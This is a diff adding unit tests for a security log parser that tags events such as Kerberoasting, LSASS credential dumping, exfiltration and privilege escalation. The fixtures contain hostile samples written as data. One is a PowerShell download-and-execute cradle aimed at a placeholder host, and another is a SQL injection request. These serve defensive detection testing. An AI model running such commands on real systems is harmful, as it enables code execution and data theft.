@@ -70,3 +70,43 @@ def test_parse_handles_malformed_lines_and_time_window():
     assert len(events) == 1
     assert events[0].src_ip == "5.6.7.8"
     assert len(warnings) == 1
+
+
+def test_parse_windows_evtx_csv_and_sysmon_events():
+    csv_payload = "\n".join([
+        "TimeCreated,EventID,Computer,TargetUserName,IpAddress,LogonType,TicketEncryptionType,ServiceName,TargetImage,TargetFilename,QueryName,ScriptBlockText",
+        "12/12/2026 10:15:00 AM,4624,RDP-SRV01.kness.local,o.koval,91.214.124.88,10,,,,,,",
+        "2026-12-12T10:16:00Z,4769,DC01.kness.local,o.koval,10.10.2.25,,0x17,mssql_svc,,,,",
+        "2026-12-12T10:17:00Z,10,DC01.kness.local,o.koval,,,,,C:\\Windows\\System32\\lsass.exe,,,",
+        "2026-12-12T10:18:00Z,11,DC01.kness.local,o.koval,,,,,,C:\\Temp\\loot.7z,,",
+        "2026-12-12T10:19:00Z,22,DC01.kness.local,o.koval,,,,,,,update.microsoft.com,",
+        "2026-12-12T10:20:00Z,4104,DC01.kness.local,o.koval,,,,,,,,IEX (New-Object Net.WebClient).DownloadString('http://x')",
+    ])
+    events, warnings = parse_logs(csv_payload)
+    assert warnings == []
+    assert len(events) == 6
+    assert "rdp_logon" in events[0].signal_tags
+    assert "kerberoasting" in events[1].signal_tags
+    assert "credential_dump" in events[2].signal_tags
+    assert "archive_collection" in events[3].signal_tags
+    assert events[4].is_noise_candidate is True
+    assert events[4].noise_reason == "routine_dns_query"
+    assert "encoded_powershell" in events[5].signal_tags
+
+
+def test_parse_cef_and_vpn_and_group_escalation():
+    raw = "\n".join([
+        "CEF:0|Fortinet|FortiWeb|7.4|1001|SQL Injection|9|rt=2026-12-12T11:00:00Z dvchost=waf-01 src=45.95.147.12 dst=10.10.2.20 dpt=443 act=blocked request=/api/login?u=1+UNION+SELECT+1",
+        "2026-12-12T11:01:00Z fw-edge01 CEF:0|PaloAlto|PAN-OS|11.0|2002|Large Outbound Transfer|8|src=10.10.2.25 dst=198.51.100.99 dpt=443 act=allowed suser=o.koval out=25000000",
+        "2026-12-12T11:02:00Z vpn-gw01 vpn-auth[2201]: Failed authentication for user=o.koval src_ip=91.214.124.88 reason=bad_password",
+        "2026-12-12T11:03:00Z bastion-01 usermod[4900]: add 'o.koval' to shadow group 'sudo'",
+    ])
+    events, warnings = parse_logs(raw)
+    assert warnings == []
+    assert len(events) == 4
+    assert "web_exploit_probe" in events[0].signal_tags
+    assert "data_exfil" in events[1].signal_tags
+    assert events[2].action == "AUTH_FAIL"
+    assert "vpn_auth_failure" in events[2].signal_tags
+    assert events[3].action == "PRIV_GROUP_ADD"
+    assert "priv_group_modify" in events[3].signal_tags
